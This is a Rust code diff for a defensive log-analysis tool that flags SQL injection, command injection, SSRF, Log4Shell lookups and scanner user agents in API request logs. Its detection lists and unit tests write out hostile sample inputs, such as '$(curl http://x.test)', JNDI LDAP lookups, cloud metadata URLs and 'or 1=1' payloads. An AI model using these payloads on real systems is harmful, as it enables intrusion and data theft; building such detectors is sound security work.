@@ -153,10 +153,32 @@ pub struct Call {
     pub effect: Effect,
     /// Set when the request itself looks like an attack.
     pub attack: Option<&'static str>,
+    /// Name of the body field that holds the attack, when it was not in the URL. Empty when
+    /// the body could not be read as fields.
+    pub attack_field: Option<String>,
+    /// Fields of the request body, as `path.to.field` and value. Passwords, tokens and OTPs
+    /// are left out. Kept apart from `params`, which are compared with Cloudflare.
+    pub body_fields: Vec<(String, String)>,
+    /// Attack tool named by the user agent.
+    pub scanner: Option<&'static str>,
+    /// A call the API made to another service. What it sent is not something a client sent.
+    pub outgoing: bool,
+    /// Types of the Blackbox security events of this request, without the ordinary ones.
+    pub security: Vec<String>,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum OtpStep {
+    Send,
+    Check,
 }
 
 /// Text that closes a value early to change a SQL or OData query.
 pub const INJECTION: &str = "Query injection";
+pub const COMMAND: &str = "Command injection";
+/// A URL that makes the server call something only the server can reach.
+pub const INTERNAL_URL: &str = "Request to an internal address";
+const LOOKUP: &str = "Log4Shell lookup";
 
 impl Call {
     pub fn ok(&self) -> bool {
@@ -169,6 +191,56 @@ impl Call {
 
     pub fn denied(&self) -> bool {
         matches!(self.status, 401 | 403)
+    }
+
+    /// Endpoints that send a one-time PIN, or check one.
+    pub fn otp_step(&self) -> Option<OtpStep> {
+        let name = self.route_key.rsplit('/').next().unwrap_or("");
+        let has = |words: &[&str]| words.iter().any(|w| name.contains(w));
+        if self.outgoing || !name.contains("otp") {
+            None
+        } else if has(&["verify", "validate", "confirm", "check"]) {
+            Some(OtpStep::Check)
+        } else if has(&["send", "request", "generate"]) {
+            Some(OtpStep::Send)
+        } else {
+            None
+        }
+    }
+
+    /// The account a login or OTP call is about. A client ID can name an app, so it is not used.
+    pub fn account(&self) -> Option<(RecordKind, &str)> {
+        if let Some(user) = self.token.as_ref().and_then(|t| t.user.as_deref()) {
+            return Some((RecordKind::User, user));
+        }
+        [RecordKind::Email, RecordKind::User, RecordKind::IdNumber]
+            .into_iter()
+            .find_map(|kind| self.records.iter().find(|r| r.kind == kind))
+            .map(|r| (r.kind, r.value.as_str()))
+            .or_else(|| {
+                let user = self.user.as_deref()?;
+                (!matches!(user, "anonymous" | "unknown" | "null" | "n/a" | "-")).then_some((RecordKind::User, user))
+            })
+    }
+
+    /// Add what the second copy of the same request knows and this one does not.
+    fn absorb(&mut self, other: Call) {
+        if self.ip == IpLink::Unknown {
+            self.ip = other.ip;
+        }
+        self.user = self.user.take().or(other.user);
+        self.token = self.token.take().or(other.token);
+        self.scanner = self.scanner.or(other.scanner);
+        if self.attack.is_none() {
+            self.attack = other.attack;
+            self.attack_field = other.attack_field;
+        }
+        if self.body_fields.is_empty() {
+            self.body_fields = other.body_fields;
+        }
+        self.records.extend(other.records);
+        self.records.sort();
+        self.records.dedup();
     }
 }
 
@@ -185,7 +257,12 @@ pub fn collect_calls(entries: &[LogEntry]) -> Vec<Call> {
             Some((e.correlation_id()?, user.to_ascii_lowercase()))
         })
         .collect();
+    let mut security = Vec::new();
     for (i, entry) in entries.iter().enumerate() {
+        if entry.collection_name() == Some("security_events") {
+            security.push(i);
+            continue;
+        }
         let Some(mut call) = call_from_entry(i, entry) else { continue };
         if call.user.is_none() {
             call.user = call.correlation.as_deref().and_then(|c| users.get(c).cloned());
@@ -193,19 +270,104 @@ pub fn collect_calls(entries: &[LogEntry]) -> Vec<Call> {
         if let Some(corr) = call.correlation.clone() {
             let key = (corr, format!("{} {}", call.method, call.route_key), call.status);
             if let Some(&at) = seen.get(&key) {
-                let first = &mut calls[at];
-                if first.ip == IpLink::Unknown {
-                    first.ip = call.ip;
-                }
-                first.user = first.user.take().or(call.user);
+                calls[at].absorb(call);
                 continue;
             }
             seen.insert(key, calls.len());
         }
         calls.push(call);
     }
+    add_security_events(entries, &security, &mut calls);
     calls.sort_by_key(|c| c.time_ms);
     calls
+}
+
+/// Blackbox writes sign-in and access results as separate events. They go to the request with
+/// the same trace. An event without a request becomes a call with status 0.
+fn add_security_events(entries: &[LogEntry], events: &[usize], calls: &mut Vec<Call>) {
+    if events.is_empty() {
+        return;
+    }
+    let mut by_trace: HashMap<String, Vec<usize>> = HashMap::new();
+    for (n, call) in calls.iter().enumerate().filter(|(_, c)| !c.outgoing) {
+        if let Some(trace) = &call.correlation {
+            by_trace.entry(trace.clone()).or_default().push(n);
+        }
+    }
+    for &i in events {
+        let entry = &entries[i];
+        let Some(time) = entry.timestamp else { continue };
+        let kind = security_type(entry);
+        let ordinary = SecurityKind::of(&kind) == SecurityKind::Ordinary;
+        let mut event = build_call(
+            i,
+            time.timestamp_millis(),
+            entry.request_method().unwrap_or(""),
+            entry.request_path_base().unwrap_or("(no endpoint)"),
+            &entry.query_string().unwrap_or_default(),
+            0,
+        );
+        fill_from_entry(&mut event, entry);
+        let trace = event.correlation.clone();
+        let same = trace.as_ref().and_then(|t| by_trace.get(t)).and_then(|list| {
+            list.iter().find(|&&n| calls[n].route_key == event.route_key).or(list.first()).copied()
+        });
+        match same {
+            Some(n) => {
+                calls[n].absorb(event);
+                if !ordinary {
+                    calls[n].security.push(kind);
+                }
+            }
+            None if ordinary => {}
+            None => {
+                event.security.push(kind);
+                if let Some(trace) = trace {
+                    by_trace.entry(trace).or_default().push(calls.len());
+                }
+                calls.push(event);
+            }
+        }
+    }
+}
+
+/// `authentication.failed`. Only plain names are kept, so no client text ends up in a finding.
+fn security_type(entry: &LogEntry) -> String {
+    let name = ["Operation", "EventType"]
+        .iter()
+        .find_map(|k| entry.properties.get(*k).and_then(Value::as_str))
+        .unwrap_or("")
+        .trim()
+        .to_ascii_lowercase();
+    let plain = (1..=60).contains(&name.len())
+        && name.chars().all(|c| c.is_ascii_alphabetic() || matches!(c, '.' | '_' | '-'));
+    if plain { name } else { "unnamed".into() }
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum SecurityKind {
+    /// A sign-in or permission check that worked.
+    Ordinary,
+    /// A token or login that was refused.
+    Failed,
+    /// Signed in, but not allowed.
+    Denied,
+    /// Asked to sign in first. Expired sessions do this all day.
+    Challenge,
+    Unknown,
+}
+
+impl SecurityKind {
+    pub fn of(name: &str) -> Self {
+        let last = name.rsplit('.').next().unwrap_or(name);
+        match last {
+            "success" | "succeeded" | "permit" | "permitted" | "granted" => Self::Ordinary,
+            "failed" | "failure" => Self::Failed,
+            "forbid" | "forbidden" | "denied" | "deny" => Self::Denied,
+            "challenge" => Self::Challenge,
+            _ => Self::Unknown,
+        }
+    }
 }
 
 fn call_from_entry(index: usize, entry: &LogEntry) -> Option<Call> {
@@ -216,6 +378,17 @@ fn call_from_entry(index: usize, entry: &LogEntry) -> Option<Call> {
     let query = entry.query_string().unwrap_or_default();
     let mut call = build_call(index, time_ms, method, path, &query, status);
     call.start_ms = time_ms - entry.elapsed_ms().unwrap_or(0.0).max(0.0) as i64;
+    call.outgoing = entry.properties.get("EventCategory").and_then(Value::as_str) == Some("outbound_http");
+    fill_from_entry(&mut call, entry);
+    if !call.outgoing {
+        if let Some(body) = entry.properties.get("RequestBody") {
+            read_body(&mut call, body);
+        }
+    }
+    Some(call)
+}
+
+fn fill_from_entry(call: &mut Call, entry: &LogEntry) {
     call.user = entry.user_id().map(str::to_ascii_lowercase);
     if let Some(ip) = entry.source_ip() {
         call.ip = IpLink::Recorded(ip.to_string());
@@ -226,7 +399,30 @@ fn call_from_entry(index: usize, entry: &LogEntry) -> Option<Call> {
         .unwrap_or("")
         .to_string();
     call.correlation = entry.correlation_id().map(str::to_string);
-    Some(call)
+    if !call.outgoing {
+        call.scanner = user_agent(entry).and_then(|a| scanner_name(&a));
+    }
+}
+
+fn user_agent(entry: &LogEntry) -> Option<String> {
+    let direct = ["UserAgent", "User-Agent", "ClientRequestUserAgent"]
+        .iter()
+        .find_map(|k| entry.properties.get(*k).and_then(Value::as_str));
+    let header = || {
+        let headers = entry.properties.get("RequestHeaders")?.as_object()?;
+        let (_, value) = headers.iter().find(|(k, _)| k.eq_ignore_ascii_case("user-agent"))?;
+        value.as_str().or_else(|| value.get(0)?.as_str())
+    };
+    direct.or_else(header).map(str::to_ascii_lowercase)
+}
+
+fn scanner_name(agent: &str) -> Option<&'static str> {
+    const SCANNERS: &[&str] = &[
+        "sqlmap", "nikto", "nuclei", "nmap", "masscan", "zgrab", "gobuster", "dirbuster", "dirsearch",
+        "feroxbuster", "ffuf", "wfuzz", "wpscan", "acunetix", "netsparker", "nessus", "openvas", "zaproxy",
+        "burpsuite", "arachni", "havij", "jaeles",
+    ];
+    SCANNERS.iter().find(|s| agent.contains(**s)).copied()
 }
 
 pub fn build_call(
@@ -269,7 +465,115 @@ pub fn build_call(
         server: String::new(),
         correlation: None,
         attack,
+        attack_field: None,
+        body_fields: Vec::new(),
+        scanner: None,
+        outgoing: false,
+        security: Vec::new(),
     }
+}
+
+// ---- Request body ----
+
+const BODY_BYTES: usize = 256 * 1024;
+const BODY_DEPTH: usize = 6;
+const BODY_FIELDS: usize = 300;
+const VALUE_BYTES: usize = 4096;
+const BODY_RECORDS: usize = 50;
+
+fn read_body(call: &mut Call, body: &Value) {
+    let mut fields = Vec::new();
+    let mut unread = None;
+    match body {
+        Value::String(text) => {
+            let text = text.trim();
+            if text.len() > BODY_BYTES {
+                return;
+            }
+            if text.starts_with(['{', '[']) {
+                match serde_json::from_str(text) {
+                    Ok(value) => walk_body("", &value, 0, &mut fields),
+                    Err(_) => unread = Some(text),
+                }
+            } else if text.contains('=') && !text.contains(['\n', '<']) {
+                for (name, value) in parse_query_params(text) {
+                    add_field(&field_path("", &name), &name, &value, &mut fields);
+                }
+            } else {
+                unread = Some(text);
+            }
+        }
+        other => walk_body("", other, 0, &mut fields),
+    }
+    if call.attack.is_none() {
+        let found = fields
+            .iter()
+            .filter_map(|(name, value)| Some((body_attack(name, value)?, name.clone())))
+            // Injection says the most, so it wins from other signs in the same body.
+            .min_by_key(|(reason, _)| *reason != INJECTION)
+            .or_else(|| Some((body_attack("", unread?)?, String::new())));
+        if let Some((reason, name)) = found {
+            call.attack = Some(reason);
+            call.attack_field = Some(name);
+        }
+    }
+    let records = fields.iter().filter_map(|(path, value)| {
+        let kind = RecordKind::from_param(path.rsplit('.').next().unwrap_or(path))?;
+        Some(Record { kind, value: record_value(value)? })
+    });
+    call.records.extend(records.take(BODY_RECORDS));
+    call.records.sort();
+    call.records.dedup();
+    call.body_fields = fields;
+}
+
+fn walk_body(path: &str, value: &Value, depth: usize, out: &mut Vec<(String, String)>) {
+    if depth > BODY_DEPTH || out.len() >= BODY_FIELDS {
+        return;
+    }
+    match value {
+        Value::Object(map) => {
+            for (name, value) in map.iter().filter(|(name, _)| !is_secret(name)) {
+                walk_body(&field_path(path, name), value, depth + 1, out);
+            }
+        }
+        Value::Array(list) => list.iter().for_each(|v| walk_body(path, v, depth + 1, out)),
+        Value::String(text) => {
+            // JSON inside a string is read too. Its quotes would look like injection.
+            if text.trim_start().starts_with(['{', '[']) {
+                if let Ok(inner) = serde_json::from_str::<Value>(text) {
+                    return walk_body(path, &inner, depth + 1, out);
+                }
+            }
+            add_field(path, "", text, out);
+        }
+        Value::Number(n) => add_field(path, "", &n.to_string(), out),
+        Value::Bool(_) | Value::Null => {}
+    }
+}
+
+fn add_field(path: &str, name: &str, value: &str, out: &mut Vec<(String, String)>) {
+    if out.len() < BODY_FIELDS && !value.trim().is_empty() && !is_secret(name) {
+        let end = (0..=value.len().min(VALUE_BYTES)).rev().find(|&i| value.is_char_boundary(i)).unwrap_or(0);
+        out.push((path.to_string(), value[..end].to_string()));
+    }
+}
+
+/// The client chooses the names, so anything that does not look like a field name is hidden.
+fn field_path(parent: &str, name: &str) -> String {
+    let plain = (1..=40).contains(&name.len())
+        && name.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '-'))
+        && name.chars().filter(char::is_ascii_digit).count() < 6;
+    let name = if plain { name } else { "(other)" };
+    if parent.is_empty() { name.to_string() } else { format!("{parent}.{name}") }
+}
+
+fn is_secret(name: &str) -> bool {
+    let lower = name.to_ascii_lowercase();
+    ["password", "passwd", "passcode", "secret", "token", "captcha", "signature", "credential"]
+        .iter()
+        .any(|w| lower.contains(w))
+        || camel_words(name).iter().any(|w| matches!(w.as_str(), "pwd" | "otp" | "pin" | "cvv" | "jwt" | "code"))
 }
 
 /// A usable ID, or `None` for empty placeholders and attack text.
@@ -439,19 +743,19 @@ fn camel_words(name: &str) -> Vec<String> {
 fn attack_reason(path: &str, params: &[(String, String)]) -> Option<&'static str> {
     // Attackers often encode twice to get past filters.
     let path = percent_decode(&percent_decode(path)).to_ascii_lowercase();
-    let texts = || params.iter().flat_map(|(k, v)| [percent_decode(k), percent_decode(v)]);
-    if injection_reason(&path).is_some() || texts().any(|t| injection_reason(&t).is_some()) {
+    let texts: Vec<String> =
+        params.iter().flat_map(|(k, v)| [percent_decode(k), percent_decode(v)]).collect();
+    if injection_reason(&path).is_some() || texts.iter().any(|t| injection_reason(t).is_some()) {
         return Some(INJECTION);
     }
-    let traversal = |t: &str| {
-        ["../", "..\\", "/etc/passwd", "win.ini"].iter().any(|p| t.contains(p))
-    };
-    if traversal(&path) || texts().any(|t| traversal(&t.to_ascii_lowercase())) {
-        return Some("Path traversal");
+    let lower: Vec<String> = texts.iter().map(|t| t.to_ascii_lowercase()).collect();
+    if let Some((reason, _)) =
+        TEXT_SIGNS.iter().find(|(_, sign)| sign(&path) || lower.iter().any(|t| sign(t)))
+    {
+        return Some(reason);
     }
-    let script = |t: &str| ["<script", "javascript:", "onerror="].iter().any(|p| t.contains(p));
-    if script(&path) || texts().any(|t| script(&t.to_ascii_lowercase())) {
-        return Some("Script injection");
+    if params.iter().any(|(name, value)| is_internal_url(name, &percent_decode(value))) {
+        return Some(INTERNAL_URL);
     }
     const SCANNED: &[&str] = &[
         ".env", ".git", ".aws", ".svn", "wp-", "phpmyadmin", "actuator", "web.config",
@@ -461,6 +765,97 @@ fn attack_reason(path: &str, params: &[(String, String)]) -> Option<&'static str
         return Some("Scanner path");
     }
     None
+}
+
+/// Signs that mean the same in a path, a parameter and a body. The text is lowercase.
+const TEXT_SIGNS: &[(&str, fn(&str) -> bool)] = &[
+    ("Path traversal", |t| ["../", "..\\", "/etc/passwd", "win.ini"].iter().any(|p| t.contains(p))),
+    ("Script injection", |t| ["<script", "javascript:", "onerror="].iter().any(|p| t.contains(p))),
+    (LOOKUP, |t| ["${jndi:", "${${", "${lower:", "${upper:", "${env:"].iter().any(|p| t.contains(p))),
+    (COMMAND, is_command),
+];
+
+fn body_attack(path: &str, value: &str) -> Option<&'static str> {
+    if injection_in_body(value) {
+        return Some(INJECTION);
+    }
+    let lower = value.to_ascii_lowercase();
+    if let Some((reason, _)) = TEXT_SIGNS.iter().find(|(_, sign)| sign(&lower)) {
+        return Some(reason);
+    }
+    is_internal_url(path.rsplit('.').next().unwrap_or(path), value).then_some(INTERNAL_URL)
+}
+
+/// A shell separator directly followed by a command as an attacker would write it. A word such
+/// as `curl` on its own is ordinary text.
+fn is_command(text: &str) -> bool {
+    const COMMANDS: &[&str] = &[
+        "whoami", "cat /", "ls -", "ls /", "id;", "uname -", "wget http", "wget -", "curl http", "curl -",
+        "nslookup ", "ping -", "nc -", "bash -", "sh -", "/bin/", "powershell -", "powershell.exe", "cmd.exe",
+        "cmd /c", "certutil -", "ipconfig", "ifconfig", "net user",
+    ];
+    let runs = |rest: &str| {
+        let rest = rest.trim_start();
+        COMMANDS.iter().any(|c| {
+            rest.strip_prefix(c).is_some_and(|after| {
+                !c.ends_with(|l: char| l.is_ascii_alphanumeric()) || !after.starts_with(|n: char| n.is_ascii_alphanumeric()) || c.ends_with("http")
+            })
+        }) || rest.strip_prefix("sleep ").is_some_and(|n| n.starts_with(|d: char| d.is_ascii_digit()))
+    };
+    [";", "|", "&", "`", "$(", "\n"].iter().any(|sep| text.match_indices(sep).any(|(i, _)| runs(&text[i + sep.len()..])))
+}
+
+/// A URL the server itself would open: cloud metadata, a local file, or a private host.
+fn is_internal_url(name: &str, value: &str) -> bool {
+    let value = value.trim().to_ascii_lowercase();
+    if ["169.254.169.254", "metadata.google.internal", "100.100.100.200"].iter().any(|h| value.contains(h))
+        || ["file://", "gopher://", "dict://"].iter().any(|p| value.starts_with(p))
+    {
+        return true;
+    }
+    // The browser follows these, not the server. Test sites use localhost here.
+    let name = name.to_ascii_lowercase();
+    if ["return", "redirect", "callback", "refer", "origin", "logout"].iter().any(|w| name.contains(w)) {
+        return false;
+    }
+    let Some(rest) = value.strip_prefix("http://").or_else(|| value.strip_prefix("https://")) else {
+        return false;
+    };
+    let host = rest.split(['/', '?', '#']).next().unwrap_or("");
+    let host = host.rsplit('@').next().unwrap_or(host);
+    if host.starts_with("[::1]") {
+        return true;
+    }
+    let host = host.split(':').next().unwrap_or(host);
+    match host.parse::<std::net::Ipv4Addr>() {
+        Ok(ip) => ip.is_loopback() || ip.is_private() || ip.is_link_local() || ip.is_unspecified(),
+        // `http://2130706433` is another way to write 127.0.0.1.
+        Err(_) => host == "localhost" || host.ends_with(".internal") || (host.len() >= 8 && host.chars().all(|c| c.is_ascii_digit())),
+    }
+}
+
+/// Bodies hold sentences and formatted text, where a quote before `and` or `;` is normal. So
+/// this asks for more than [`injection_reason`] does.
+fn injection_in_body(value: &str) -> bool {
+    let text = query_text(value);
+    if SQL_WORDS.iter().any(|p| text.contains(p)) {
+        return true;
+    }
+    if text.len() > 200 || text.contains(['<', '{']) {
+        return false;
+    }
+    const VERBS: &[&str] = &["drop ", "select ", "insert ", "update ", "delete ", "exec ", "declare ", "waitfor ", "--"];
+    text.match_indices(['\'', '"']).any(|(i, _)| {
+        let rest = text[i + 1..].trim_start_matches([' ', ')', '%']);
+        if let Some(after) = rest.strip_prefix("--") {
+            return after.trim_matches([' ', '-']).len() <= 1;
+        }
+        if let Some(after) = rest.strip_prefix(';') {
+            return VERBS.iter().any(|v| after.trim_start().starts_with(v));
+        }
+        let condition = rest.strip_prefix("or ").or_else(|| rest.strip_prefix("and "));
+        condition.is_some_and(|c| c.contains('=') || c.contains("select ") || c.contains(" like '") || is_odata(c))
+    })
 }
 
 fn query_text(text: &str) -> String {
@@ -477,20 +872,21 @@ fn is_odata(text: &str) -> bool {
 
 /// True when the injected text uses OData syntax rather than SQL.
 pub fn uses_odata(call: &Call) -> bool {
-    call.params.iter().any(|(_, v)| {
+    call.params.iter().chain(&call.body_fields).any(|(_, v)| {
         let text = query_text(&percent_decode(v));
         injection_reason(&text).is_some() && is_odata(&text)
     })
 }
 
+const SQL_WORDS: &[&str] = &[
+    "union select", "union all select", "waitfor delay", "information_schema", "xp_cmdshell",
+    "sysobjects", "pg_sleep(", "benchmark(", "or 1=1", "or '1'='1",
+];
+
 /// Conservative check. Names such as `O'Reilly` must not match.
 pub fn injection_reason(text: &str) -> Option<&'static str> {
     let text = query_text(text);
-    const CLEAR: &[&str] = &[
-        "union select", "union all select", "waitfor delay", "information_schema", "xp_cmdshell",
-        "sysobjects", "pg_sleep(", "benchmark(", "or 1=1", "or '1'='1",
-    ];
-    if CLEAR.iter().any(|p| text.contains(p)) {
+    if SQL_WORDS.iter().any(|p| text.contains(p)) {
         return Some("SQL keywords");
     }
     for (i, _) in text.match_indices(['\'', '"']) {
@@ -568,6 +964,115 @@ mod tests {
         assert_eq!(call("GET", "/Api/File", "?p=%252e%252e%252fweb", 400).attack, Some("Path traversal"));
         assert_eq!(call("GET", "/.git/config", "", 404).attack, Some("Scanner path"));
         assert_eq!(call("GET", "/Api/Crm/Client", "?crmNo=12", 200).attack, None);
+    }
+
+    #[test]
+    fn new_attack_signs_are_found_and_ordinary_values_are_not() {
+        let sign = |query: &str| call("GET", "/Api/Fetch", query, 200).attack;
+        for (query, want) in [
+            ("?host=a.com;whoami", COMMAND),
+            ("?host=a.com%26%26cat%20/etc/hosts", COMMAND),
+            ("?host=$(curl%20http://x.test)", COMMAND),
+            ("?host=a|powershell%20-enc%20AAAA", COMMAND),
+            ("?u=http://169.254.169.254/latest/meta-data", INTERNAL_URL),
+            ("?u=file:///c:/secret.txt", INTERNAL_URL),
+            ("?u=http://10.1.2.3:8080/admin", INTERNAL_URL),
+            ("?u=http://2130706433/", INTERNAL_URL),
+            ("?q=${jndi:ldap://x.test/a}", LOOKUP),
+            ("?q=${${lower:j}ndi:ldap://x.test/a}", LOOKUP),
+        ] {
+            assert_eq!(sign(query), Some(want), "{query}");
+        }
+        for query in [
+            "?name=O'Reilly", "?u=https://www.example.com/page?id=1", "?returnUrl=http://localhost:4200/home",
+            "?q=salt; curl your hair & sleep well", "?q=Smith & Sons | Attorneys", "?q=eat; sleep well",
+            "?q=whoamix;whoamix", "?price=${amount}", "?ip=10.1.2.3",
+        ] {
+            assert_eq!(sign(query), None, "{query}");
+        }
+    }
+
+    fn blackbox(collection: &str, extra: &str) -> String {
+        format!(
+            "{{\"Timestamp\":\"2026-01-05T04:00:00Z\",\"Level\":\"Information\",\"TraceId\":\"t1\",\"MessageTemplate\":\"x\",\"Properties\":{{\"Collection\":\"{collection}\",\"RequestMethod\":\"POST\",\"RequestPath\":\"/A/User/Save\"{extra}}}}}"
+        )
+    }
+
+    fn calls(lines: &[String]) -> Vec<Call> {
+        collect_calls(&crate::parse::parse_ndjson(&lines.join("\n"), std::path::Path::new("t.json"), 0).entries)
+    }
+
+    fn with_body(body: Value) -> Call {
+        calls(&[blackbox("api_requests", &format!(",\"StatusCode\":200,\"RequestBody\":{body}"))]).remove(0)
+    }
+
+    #[test]
+    fn body_attacks_name_the_field_and_never_keep_secrets() {
+        let c = with_body(serde_json::json!(r#"{"user":{"email":"x' or 1=1--"},"password":"hunter2' or 1=1--","otpCode":"123456"}"#));
+        assert_eq!((c.attack, c.attack_field.as_deref()), (Some(INJECTION), Some("user.email")));
+        assert!(c.body_fields.iter().all(|(_, v)| !v.contains("hunter2") && !v.contains("123456")));
+
+        let c = with_body(serde_json::json!("name=a%3Bwhoami&pwd=x"));
+        assert_eq!((c.attack, c.attack_field.as_deref()), (Some(COMMAND), Some("name")));
+        assert_eq!(c.body_fields.len(), 1);
+
+        let c = with_body(serde_json::json!({"jane@example.com": "${jndi:ldap://x}"}));
+        assert_eq!(c.attack_field.as_deref(), Some("(other)"), "a name from the client can hold client data");
+
+        let c = with_body(serde_json::json!(r#"{"q":"1 union select 1", broken"#));
+        assert_eq!((c.attack, c.attack_field.as_deref()), (Some(INJECTION), Some("")));
+    }
+
+    #[test]
+    fn ordinary_body_text_is_not_an_attack() {
+        for text in [
+            "O'Reilly", "He said \"yes\" and (maybe) left", "the 'old' one; then the new one", "'quoted' -- and then more text",
+            "<p style='font-family:\"Arial\";'>Hi</p>", "{\"a\":\"b\",\"c\":\"d\"}", "Terms & conditions; see http://www.example.com",
+        ] {
+            assert_eq!(with_body(serde_json::json!({ "comment": text })).attack, None, "{text}");
+        }
+    }
+
+    #[test]
+    fn body_evidence_survives_when_the_file_log_has_the_same_request() {
+        let file = blackbox("", ",\"StatusCode\":200");
+        let both = blackbox("api_requests", ",\"StatusCode\":200,\"ClientIp\":\"203.0.113.5\",\"RequestBody\":\"{\\\"userId\\\":\\\"U-9\\\",\\\"note\\\":\\\"${jndi:x}\\\"}\"");
+        let found = calls(&[file, both]);
+        assert_eq!(found.len(), 1);
+        assert_eq!(found[0].attack, Some(LOOKUP));
+        assert_eq!(found[0].records, vec![Record { kind: RecordKind::User, value: "u-9".into() }]);
+        assert_eq!(found[0].ip.ip(), Some("203.0.113.5"));
+        assert!(found[0].params.is_empty(), "Cloudflare compares these with the URL");
+    }
+
+    #[test]
+    fn calls_the_api_makes_itself_are_not_blamed_on_a_client() {
+        let line = blackbox("api_requests", ",\"EventCategory\":\"outbound_http\",\"StatusCode\":200,\"RequestBody\":\"{\\\"q\\\":\\\"x' or 1=1--\\\"}\"");
+        let c = &calls(&[line])[0];
+        assert!(c.outgoing && c.attack.is_none() && c.body_fields.is_empty());
+    }
+
+    #[test]
+    fn security_events_join_their_request_or_stand_alone() {
+        let event = |kind: &str| blackbox("security_events", &format!(",\"Operation\":\"{kind}\",\"ClientIp\":\"203.0.113.5\",\"UserAgent\":\"sqlmap/1.8\""));
+        let joined = calls(&[blackbox("api_requests", ",\"StatusCode\":401"), event("authentication.failed"), event("authentication.success")]);
+        assert_eq!(joined.len(), 1);
+        assert_eq!(joined[0].security, vec!["authentication.failed"]);
+        assert_eq!((joined[0].ip.ip(), joined[0].scanner, joined[0].status), (Some("203.0.113.5"), Some("sqlmap"), 401));
+
+        let alone = calls(&[event("authorization.permit"), event("account.takeover"), event("jane@example.com")]);
+        assert_eq!(alone.len(), 1, "both belong to one trace, and a permit is ordinary");
+        assert_eq!((alone[0].status, alone[0].security.clone()), (0, vec!["account.takeover".to_string(), "unnamed".into()]));
+    }
+
+    #[test]
+    fn otp_steps_and_accounts_are_read() {
+        let step = |path: &str| call("POST", path, "", 200).otp_step();
+        assert_eq!(step("/Auth/Account/ResendOtpSms"), Some(OtpStep::Send));
+        assert_eq!(step("/Auth/Account/LoginVerifyOtp"), Some(OtpStep::Check));
+        assert_eq!(step("/Auth/Account/GetOtpDeliveryChannel"), None);
+        assert_eq!(call("POST", "/A/Login", "?username=Jane&clientId=web", 400).account(), Some((RecordKind::Email, "jane")));
+        assert_eq!(call("POST", "/A/Login", "?clientId=web", 400).account(), None);
     }
 
     #[test]
